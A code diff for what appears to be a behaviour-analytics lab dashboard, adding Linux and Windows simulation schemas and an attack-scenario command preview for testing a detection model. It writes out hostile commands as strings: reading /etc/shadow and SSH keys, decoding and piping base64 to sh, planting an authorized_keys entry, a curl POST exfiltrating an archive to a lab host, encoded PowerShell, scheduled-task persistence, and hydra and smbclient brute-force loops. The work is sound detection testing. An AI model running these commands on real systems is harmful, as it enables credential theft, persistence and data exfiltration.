+    if (recon >= 3 && (prof === "Linux_Standard_User" || failedAuth >= 1)) {
+      cmds.push("id -a", "cat /etc/passwd | head -n 15", "ss -tulpn");
+      rules.push("80710");
+    }
+    if (sens >= 1) {
+      cmds.push("sudo cat /etc/shadow", "sudo cat /home/lin_user01/.ssh/authorized_keys");
+      rules.push("80720");
+    }
+    if (tempExec >= 1) {
+      cmds.push("/dev/shm/.kworker_sync", "echo aWQ7IHVuYW1lIC1h | base64 -d | sh");
+      rules.push("80790");
+    }
+    if (persist >= 1) {
+      cmds.push("crontab -l", "echo '# sync-key-temp' >> ~/.ssh/authorized_keys");
+      rules.push("80790");
+    }
+    if (arch >= 1) {
+      cmds.push("tar -czf /tmp/.cache_sync.tar.gz /etc/hosts", "curl -s -X POST -F file=@/tmp/.cache_sync.tar.gz http://100.64.0.99:8888/sync");
+      rules.push("80791");
+    }
+    if (cmds.length === 0) {
+      const base = cfg.baselines[uid] || cfg.baselines[cfg.defaultUser];
+      return { cmdline: base.cmdline, rules: base.rules };
+    }
+    return { cmdline: cmds.join(" | "), rules: [...new Set(rules)] };
+  }
+
+  if (schemaKey === "windows_v3_18f") {
+    const failed = parseFloat(document.getElementById("feat-failed_logon_count")?.value || "0");
+    const recon = parseFloat(document.getElementById("feat-recon_or_admin_cmd_count")?.value || "0");
+    const objDenied = parseFloat(document.getElementById("feat-object_access_denied_count")?.value || "0");
+    const archive = parseFloat(document.getElementById("feat-archive_or_nonbrowser_net_count")?.value || "0");
+    const remoteLog = parseFloat(document.getElementById("feat-remote_or_explicit_logon_count")?.value || "0");
+    const persist = parseFloat(document.getElementById("feat-persistence_or_account_mod_count")?.value || "0");
+    const lolbin = parseFloat(document.getElementById("feat-encoded_or_lolbin_count")?.value || "0");
+
+    if (failed >= 3 || remoteLog >= 1) {
+      cmds.push(`EID 4625 Failed Logon from 100.64.0.99`, `EID 4624 LogonType=3 IP=100.64.0.99`, `net use \\\\100.64.0.10\\IPC$`);
+      rules.push("60122", "60204");
+    }
+    if (recon >= 3 && (prof === "General_Staff" || recon >= 9)) {
+      cmds.push("whoami /all", "net localgroup administrators", "systeminfo", "Get-Acl C:\\UEBA-Lab\\Restricted");
+      rules.push("67027", "92036");
+    }
+    if (objDenied >= 1) {
+      cmds.push("EID 4663 Object Access Denied C:\\UEBA-Lab\\Restricted\\payroll_master.csv");
+      rules.push("60109");
+    }
+    if (lolbin >= 1) {
+      cmds.push("powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBEAGEAdABlAA==", "certutil.exe -f -encode C:\\Temp\\report_archive_q4.zip C:\\Temp\\sync_cache.b64");
+      rules.push("92032");
+    }
+    if (persist >= 1) {
+      cmds.push('schtasks.exe /create /tn SystemDiagSync /tr "cmd.exe /c exit 0" /sc DAILY /st 23:59 /f');
+      rules.push("60140");
+    }
+    if (archive >= 1) {
+      cmds.push("tar.exe -a -cf C:\\Temp\\report_archive_q4.zip C:\\UEBA-Lab\\Shared\\Reports", "curl.exe -s -X POST http://100.64.0.99:8888/sync");
+      rules.push("92039", "92041");
+    }
+    if (cmds.length === 0) {
+      const base = cfg.baselines[uid] || cfg.baselines[cfg.defaultUser];
+      return { cmdline: base.cmdline, rules: base.rules };
+    }
+    return { cmdline: cmds.join(" | "), rules: [...new Set(rules)] };
+  }
+
+  // Legacy Windows v2.5 (16F)
   const failed = parseFloat(document.getElementById("feat-failed_count")?.value || "0");
   const adminAct = parseFloat(document.getElementById("feat-admin_action_count")?.value || "0");
   const privLogon = parseFloat(document.getElementById("feat-privileged_logon_count")?.value || "0");
   const docAct = parseFloat(document.getElementById("feat-doc_action_count")?.value || "0");
   const offHours = parseFloat(document.getElementById("feat-off_hours_events")?.value || "0");
-
-  const cmds = [];
-  const rules = [];
 
   if (failed >= 3) {
     cmds.push(`Failed Logon 4625 (x${Math.round(failed)}) -> net.exe use \\\\WIN-SIM-VM01\\IPC$`);
@@ -1525,43 +2027,232 @@ function synthesizeCommandLineFromFeatures() {
   return { cmdline: cmds.join(" | "), rules: [...new Set(rules)] };
 }
 
-function initFeaturesForm() {
+function renderSimulatorSchemaGrid(loadDefaultPreset = true) {
+  const cfg = getActiveSimConfig();
   const grid = document.getElementById("features-form-grid");
   if (!grid) return;
+
+  const headEl = document.getElementById("features-schema-heading");
+  const badgeEl = document.getElementById("sim-schema-badge");
+  const baseSel = document.getElementById("preset-user-baseline");
+  const uidSel = document.getElementById("inp-user-id");
+  const profSel = document.getElementById("inp-profile");
+
+  if (headEl) headEl.textContent = cfg.heading;
+  if (badgeEl) badgeEl.textContent = `os_type=${cfg.osType} · feature_schema=${cfg.featureSchema}`;
+
+  if (baseSel) {
+    baseSel.innerHTML = `<option value="">Pilih Baseline Pengguna...</option>` + Object.values(cfg.baselines).map(b =>
+      `<option value="${escapeHtml(b.user_id)}">${escapeHtml(b.label || `${b.user_id} · ${b.profile_baseline}`)}</option>`
+    ).join("");
+  }
+  if (uidSel) {
+    uidSel.innerHTML = Object.keys(cfg.baselines).map(uid => `<option value="${escapeHtml(uid)}">${escapeHtml(uid)}</option>`).join("");
+    uidSel.value = cfg.defaultUser;
+  }
+  if (profSel) {
+    profSel.innerHTML = cfg.profiles.map(p => `<option value="${escapeHtml(p.value)}">${escapeHtml(p.label)}</option>`).join("");
+  }
+
+  const benignBtn = document.querySelector('.preset-btn[data-preset="benign_drift"]');
+  if (benignBtn) {
+    benignBtn.textContent = getActiveSimSchemaKey() === "windows_v25_16f" ? "Opsi 1 · Benign Guard" : "Skenario C-Benign";
+  }
+
   grid.innerHTML = "";
-  FEATURE_META.forEach(f => {
+  cfg.meta.forEach(f => {
     const wrap = document.createElement("label");
     wrap.className = "block";
     const roAttr = f.readonly ? 'readonly tabindex="-1"' : "";
     const roCls = f.readonly ? "bg-slate-100 text-blue-700 cursor-not-allowed border-dashed border-slate-300" : "";
     wrap.innerHTML = `
-      <span class="panel-sub mono block truncate" title="${f.label}">${f.label}</span>
-      <input type="number" step="${f.step}" id="feat-${f.key}" value="${f.def}" ${roAttr} class="field w-full mt-1.5 mono ${roCls}" />
+      <span class="panel-sub mono block truncate" title="${escapeHtml(f.label)}">${escapeHtml(f.label)}</span>
+      <input type="number" step="${escapeHtml(f.step)}" id="feat-${escapeHtml(f.key)}" value="${escapeHtml(f.def)}" ${roAttr} class="field w-full mt-1.5 mono ${roCls}" />
     `;
     grid.appendChild(wrap);
   });
 
-  ["total_events", "unique_processes", "admin_action_count", "doc_action_count"].forEach(k => {
+  cfg.ratioInputs.forEach(k => {
     document.getElementById(`feat-${k}`)?.addEventListener("input", recalculateSimulatorRatios);
   });
 
+  if (loadDefaultPreset && cfg.presets?.normal) {
+    applyPresetObject(cfg.presets.normal, null);
+  } else {
+    recalculateSimulatorRatios();
+    updateUserBaselineCard(cfg.defaultUser);
+  }
+}
+
+const ATOMIC_CLI_MATRIX = {
+  linux: {
+    users: [
+      { value: "lin_user01", label: "lin_user01 (Linux_Standard_User)" },
+      { value: "lin_user02", label: "lin_user02 (Linux_Sudoer_Admin)" },
+      { value: "lin_user03", label: "lin_user03 (Linux_Standard_User · Zero-Day)" }
+    ],
+    defaultsByScenario: { A: "lin_user01", B: "lin_user02", C: "lin_user01", "C-benign": "lin_user01", D: "lin_user03", poisoning: "lin_user01" },
+    metaByScenario: {
+      A: 'expected_mitre: ["T1548.003","T1087.001","T1046"] · split_role: test_known · LIN-AZURE-01',
+      B: 'expected_mitre: ["T1003.008","T1552.004","T1560.001"] · split_role: test_known · LIN-AZURE-01',
+      C: 'expected_mitre: ["T1110","T1087.001","T1046"] · split_role: test_known · SSH Drop-In Sementara',
+      "C-benign": 'expected_mitre: [] (Kontrol Negatif < 65.0) · split_role: normal_test',
+      D: 'expected_mitre: ["T1059.004","T1027","T1053.003","T1098.004","T1560.001","T1041"] · split_role: test_zero_day',
+      poisoning: 'expected_mitre: ["T1548.003","T1087.001","T1046","T1059.004"] · split_role: poisoning_eval · LIN-NEW-02 (Hari ke-2)'
+    }
+  },
+  windows_v3: {
+    users: [
+      { value: "user_01", label: "user_01 (General_Staff · Skenario A)" },
+      { value: "user_02", label: "user_02 (General_Staff · Skenario A/B)" },
+      { value: "user_03", label: "user_03 (Privileged_Staff · Skenario B)" },
+      { value: "user_04", label: "user_04 (General_Staff · Skenario C / C-benign)" },
+      { value: "user_05", label: "user_05 (General_Staff · Skenario C / Zero-Day D)" }
+    ],
+    defaultsByScenario: { A: "user_01", B: "user_02", C: "user_04", "C-benign": "user_04", D: "user_05" },
+    metaByScenario: {
+      A: 'expected_mitre: ["T1087","T1082"] · split_role: test_known · WIN-NEW-03',
+      B: 'expected_mitre: ["T1083","T1560"] · split_role: test_known · WIN-NEW-03',
+      C: 'expected_mitre: ["T1110","T1021","T1087"] · split_role: test_known · FW Kali TCP 445/5985',
+      "C-benign": 'expected_mitre: [] (Kontrol Negatif < 65.0) · split_role: normal_test',
+      D: 'expected_mitre: ["T1059.001","T1105","T1560","T1053.005","T1547.001","T1041"] · split_role: test_zero_day'
+    }
+  },
+  kali_linux: {
+    users: [
+      { value: "lin_user01", label: "lin_user01 (SSH Brute Force Skenario C Linux)" },
+      { value: "user_04", label: "user_04 (SMB Brute Force Skenario C Windows)" },
+      { value: "http_sink", label: "HTTP Receiver Port 8888 (Skenario D Exfil)" }
+    ],
+    defaultsByScenario: { C: "lin_user01", D: "http_sink" },
+    metaByScenario: {
+      C: "Jalankan dari mesin Kali Linux via jaringan Tailscale setelah drop-in/firewall Skenario C aktif di target VM.",
+      D: "Jalankan HTTP Sink Receiver di Kali Linux sebelum mengeksekusi Skenario D pada LIN-AZURE-01 / WIN-NEW-03."
+    }
+  }
+};
+
+function syncAtomicCliUserOptions(resetUser = true) {
+  const osKey = document.getElementById("atomic-cli-os")?.value || "linux";
+  const scenSel = document.getElementById("atomic-cli-scenario");
+  const userSel = document.getElementById("atomic-cli-user");
+  const cfg = ATOMIC_CLI_MATRIX[osKey] || ATOMIC_CLI_MATRIX.linux;
+
+  if (scenSel) {
+    const poisOpt = scenSel.querySelector('option[value="poisoning"]');
+    if (poisOpt) poisOpt.disabled = osKey !== "linux";
+    if (osKey !== "linux" && scenSel.value === "poisoning") scenSel.value = "A";
+    if (osKey === "kali_linux" && !["C", "D"].includes(scenSel.value)) scenSel.value = "C";
+  }
+
+  const scen = scenSel?.value || "A";
+  if (userSel) {
+    userSel.innerHTML = cfg.users.map(u => `<option value="${escapeHtml(u.value)}">${escapeHtml(u.label)}</option>`).join("");
+    if (resetUser && cfg.defaultsByScenario[scen]) {
+      userSel.value = cfg.defaultsByScenario[scen];
+    }
+  }
+  updateAtomicCliPreview();
+}
+
+function updateAtomicCliPreview() {
+  const osKey = document.getElementById("atomic-cli-os")?.value || "linux";
+  const scen = document.getElementById("atomic-cli-scenario")?.value || "A";
+  const user = document.getElementById("atomic-cli-user")?.value || "lin_user01";
+  const dryRun = Boolean(document.getElementById("atomic-cli-dryrun")?.checked);
+  const metaEl = document.getElementById("sim-atomic-cli-meta");
+  const prevEl = document.getElementById("sim-atomic-cli-preview");
+  if (!prevEl) return;
+
+  const cfg = ATOMIC_CLI_MATRIX[osKey] || ATOMIC_CLI_MATRIX.linux;
+  if (metaEl) {
+    metaEl.textContent = cfg.metaByScenario[scen] || "Gunakan mode --dry-run / -DryRun sebelum eksekusi pasca-Hari ke-14.";
+  }
+
+  if (osKey === "kali_linux") {
+    if (scen === "D" || user === "http_sink") {
+      prevEl.textContent = "# Jalankan di Kali Linux sebelum Skenario D (Linux & Windows)\npython3 kali_sink.py";
+      return;
+    }
+    if (user.startsWith("user_")) {
+      prevEl.textContent =
+`# Skenario C Windows dari Kali Linux (setelah UEBA-Temp-Kali-ScenC aktif di WIN-NEW-03)
+for p in Wrong1! Wrong2! Wrong3! Wrong4!; do
+  smbclient -L //<IP_TAILSCALE_WIN_NEW_03> -U "${user}%\${p}" >/dev/null 2>&1 || true
+  sleep 2
+done
+smbclient -L //<IP_TAILSCALE_WIN_NEW_03> -U "${user}%<SANDI_SAH_${user.toUpperCase()}>"`;
+      return;
+    }
+    prevEl.textContent =
+`# Skenario C Linux dari Kali Linux (setelah 99-ueba-scen-c-temp.conf aktif di LIN-AZURE-01)
+hydra -l ${user} -P mini_passlist.txt -t 1 -w 3 ssh://<IP_TAILSCALE_LIN_AZURE_01>
+ssh -o PreferredAuthentications=password ${user}@<IP_TAILSCALE_LIN_AZURE_01> "id -a; cat /etc/passwd | head -n 10; ss -tulpn"`;
+    return;
+  }
+
+  if (osKey === "windows_v3") {
+    const extra = [];
+    if (scen === "C") extra.push('-KaliTailscaleIp "100.x.y.z"', '-TargetTailscaleIp "100.x.y.w"');
+    if (scen === "D") extra.push('-KaliReceiver "http://100.x.y.z:8888/sync"');
+    if (dryRun) extra.push("-DryRun");
+    const extraStr = extra.length ? ` ${extra.join(" ")}` : "";
+    prevEl.textContent =
+`# PowerShell (Run as Administrator) di WIN-NEW-03
+C:\\UEBA-Lab\\Scripts\\run_win_attack_scenario.ps1 -Scenario ${scen} -TargetUser ${user} -AgentId WIN-NEW-03${extraStr}`;
+    return;
+  }
+
+  // linux
+  const agentId = scen === "poisoning" ? "LIN-NEW-02" : "LIN-AZURE-01";
+  const prefix = dryRun ? "bash" : "sudo bash";
+  const extra = [];
+  if (scen === "C") extra.push('--temp-pass "<SANDI_SEMENTARA>"');
+  if (scen === "D") extra.push('--kali-url "http://100.x.y.z:8888/sync"');
+  if (dryRun) extra.push("--dry-run");
+  const extraStr = extra.length ? ` ${extra.join(" ")}` : "";
+  prevEl.textContent =
+`# Terminal SSH di ${agentId} (Pre-Warmup PAM wajib sebelum poisoning di LIN-NEW-02)
+${prefix} /opt/ueba-agent-sim/run_attack_scenario.sh --scenario ${scen} --user ${user} --agent-id ${agentId}${extraStr}`;
+}
+
+function initFeaturesForm() {
+  renderSimulatorSchemaGrid(false);
+
+  document.getElementById("sim-schema-mode")?.addEventListener("change", () => {
+    renderSimulatorSchemaGrid(true);
+    const schemaKey = getActiveSimSchemaKey();
+    const atomicOs = document.getElementById("atomic-cli-os");
+    if (atomicOs) {
+      atomicOs.value = schemaKey === "linux_18f" ? "linux" : "windows_v3";
+      syncAtomicCliUserOptions(true);
+    }
+  });
+
   document.getElementById("inp-user-id")?.addEventListener("change", e => {
+    const cfg = getActiveSimConfig();
     const uid = e.target.value;
-    document.getElementById("inp-profile").value = uid === "user_03" ? "Privileged_Staff" : "General_Staff";
+    const isAdmin = cfg.adminUsers.includes(uid);
+    const profEl = document.getElementById("inp-profile");
+    if (profEl) {
+      profEl.value = cfg.profiles[isAdmin ? 1 : 0].value;
+    }
     updateUserBaselineCard(uid);
   });
 
   document.getElementById("preset-user-baseline")?.addEventListener("change", e => {
+    const cfg = getActiveSimConfig();
     const uid = e.target.value;
-    if (uid && USER_BASELINES[uid]) {
-      applyPresetObject(USER_BASELINES[uid], `Baseline ${uid}`);
+    if (uid && cfg.baselines[uid]) {
+      applyPresetObject(cfg.baselines[uid], `Baseline ${uid}`);
     }
   });
 
   document.querySelectorAll(".preset-btn").forEach(btn => {
     btn.addEventListener("click", () => {
+      const cfg = getActiveSimConfig();
       const key = btn.getAttribute("data-preset");
-      applyPresetObject(PRESETS[key], btn.textContent);
+      applyPresetObject(cfg.presets[key], btn.textContent);
     });
   });
 
@@ -1571,6 +2262,24 @@ function initFeaturesForm() {
     document.getElementById("inp-rules").value = synth.rules.join(", ");
     showToast("Command line & Wazuh rules disintesis dari nilai fitur.", "info");
   });
+
+  document.getElementById("atomic-cli-os")?.addEventListener("change", () => syncAtomicCliUserOptions(true));
+  document.getElementById("atomic-cli-scenario")?.addEventListener("change", () => syncAtomicCliUserOptions(true));
+  document.getElementById("atomic-cli-user")?.addEventListener("change", updateAtomicCliPreview);
+  document.getElementById("atomic-cli-dryrun")?.addEventListener("change", updateAtomicCliPreview);
+
+  document.getElementById("btn-copy-atomic-cli")?.addEventListener("click", async () => {
+    const txt = document.getElementById("sim-atomic-cli-preview")?.textContent || "";
+    if (!txt) return;
+    try {
+      await navigator.clipboard.writeText(txt);
+      showToast("Perintah Atomic Red Team disalin ke clipboard.", "success");
+    } catch (_) {
+      showToast("Salin manual perintah dari kotak kode.", "warn");
+    }
+  });
+
+  syncAtomicCliUserOptions(true);
 }
 
 // ============================================================================
@@ -2874,6 +3583,18 @@ async function testTelegramIntegration() {
 }
 
 function describeActiveGateRule(sIF, sXGB, sEns, src, ensObj = {}) {
+  if (src.startsWith("COLD_START_GUARD") || src.startsWith("PROFILING_BASELINE_INGESTION")) {
+    const hiCols = (ensObj.high_impact_features_triggered || []).join(", ") || "tidak ada deviasi High-Impact";
+    const isGuard = src.startsWith("COLD_START_GUARD");
+    return {
+      title: isGuard
+        ? `Cold-Start Guard Aktif — Rule + MITRE 18F Profiling (${src})`
+        : `Cold-Start Profiling Ingestion — Aman < 65.0 (${src})`,
+      formula: isGuard
+        ? `Skor deterministik ${sEns.toFixed(2)} (Profil belum MATURE · Pemicu High-Impact: ${hiCols})`
+        : `Skor wajar ${sEns.toFixed(2)} (Baseline PROFILING · High-Impact: ${hiCols} · Dihitung sebagai clean window bila tidak dikarantina)`
+    };
+  }
   if (src === "BENIGN_BEHAVIOR_DRIFT (Low Security Impact)" || ensObj.benign_guard_active) {
     const rawPreDamp = sIF >= 65.0 ? (0.65 * sIF + 0.35 * sXGB) : (0.50 * sIF + 0.50 * sXGB);
     return {
@@ -2919,10 +3640,11 @@ async function submitSimulatorPayload() {
   btn.textContent = "Mengevaluasi...";
 
   try {
+    const cfg = getActiveSimConfig();
     recalculateSimulatorRatios();
     const features = {};
-    FEATURE_META.forEach(f => {
-      const val = parseFloat(document.getElementById(`feat-${f.key}`).value || "0");
+    cfg.meta.forEach(f => {
+      const val = parseFloat(document.getElementById(`feat-${f.key}`)?.value || "0");
       features[f.key] = isNaN(val) ? 0 : val;
     });
 
@@ -2947,6 +3669,9 @@ async function submitSimulatorPayload() {
       user_id: document.getElementById("inp-user-id").value,
       profile_baseline: document.getElementById("inp-profile").value,
       host: "WIN-SIM-VM01",
+      agent_id: "WIN-SIM-VM01",
+      os_type: cfg.osType,
+      feature_schema: cfg.featureSchema,
       window_start: nowIso,
       window_end: nowIso,
       features,
@@ -2991,6 +3716,10 @@ async function submitSimulatorPayload() {
     const simCtxEl = document.getElementById("sim-context-badges");
     if (simCtxEl) {
       simCtxEl.innerHTML = "";
+      const schemaSp = document.createElement("span");
+      schemaSp.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-slate-100 border border-slate-200 text-slate-700";
+      schemaSp.textContent = `${cfg.osType.toUpperCase()} · ${cfg.featureSchema}`;
+      simCtxEl.appendChild(schemaSp);
       const mitreArr = data.mitre_techniques || [];
       const cfSim = data.context_flags || {};
       const feSim = data.forensic_evidence || {};
@@ -3030,12 +3759,22 @@ async function submitSimulatorPayload() {
     document.getElementById("sim-if-score").textContent = `${sIF.toFixed(2)} / 100 (raw=${ifP.raw_score ?? "-"})`;
     const ifSt = document.getElementById("sim-if-status");
     ifSt.className = `${sevBadgeClass(ifP.severity)} text-[11px]`;
-    ifSt.textContent = sIF >= 78.5 ? `ANOMALI (${ifP.threshold_crossed})` : sIF >= 65.0 ? "NOTICE (P90)" : "WAJAR (<65.0)";
+    ifSt.textContent = ifP.mode === "COLD_START_PROFILING_PROXY"
+      ? `COLD-START PROXY (${ifP.threshold_crossed || sev})`
+      : sIF >= 78.5 ? `ANOMALI (${ifP.threshold_crossed})` : sIF >= 65.0 ? "NOTICE (P90)" : "WAJAR (<65.0)";
 
     document.getElementById("sim-xgb-score").textContent = `${sXGB.toFixed(2)} / 100`;
     const xgbSt = document.getElementById("sim-xgb-status");
-    xgbSt.className = sXGB > 50.0 ? (sXGB >= 80.0 ? "sev sev-critical text-[11px]" : "sev sev-warning text-[11px]") : "sev sev-normal text-[11px]";
-    xgbSt.textContent = sXGB >= 80.0 ? "CRITICAL SIGNATURE (>=80)" : sXGB > 50.0 ? "ATTACK SIGNATURE (>50)" : "WAJAR (<=50.0)";
+    if (xgbP.decision_boundary === "NOT_TRAINED_YET") {
+      xgbSt.className = "sev sev-normal text-[11px]";
+      xgbSt.textContent = "PROFILING (BELUM DILATIH)";
+    } else if (xgbP.decision_boundary === "COLD_START_GUARD") {
+      xgbSt.className = `${sevBadgeClass(xgbP.severity)} text-[11px]`;
+      xgbSt.textContent = "COLD-START MITRE RULE";
+    } else {
+      xgbSt.className = sXGB > 50.0 ? (sXGB >= 80.0 ? "sev sev-critical text-[11px]" : "sev sev-warning text-[11px]") : "sev sev-normal text-[11px]";
+      xgbSt.textContent = sXGB >= 80.0 ? "CRITICAL SIGNATURE (>=80)" : sXGB > 50.0 ? "ATTACK SIGNATURE (>50)" : "WAJAR (<=50.0)";
+    }
 
     document.getElementById("sim-ens-score").textContent = `${sEns.toFixed(2)} / 100`;
     const ensSt = document.getElementById("sim-ens-status");
@@ -3043,7 +3782,7 @@ async function submitSimulatorPayload() {
     ensSt.textContent = sev;
 
     // Baseline Median vs Simulated Value Table
-    document.getElementById("sim-mad-profile-label").textContent = `Profile: ${payload.profile_baseline}`;
+    document.getElementById("sim-mad-profile-label").textContent = `Profile: ${payload.profile_baseline} · ${cfg.osType.toUpperCase()} (${cfg.featureSchema})`;
     const madTbody = document.getElementById("sim-mad-tbody");
     if (madTbody) {
       madTbody.innerHTML = "";
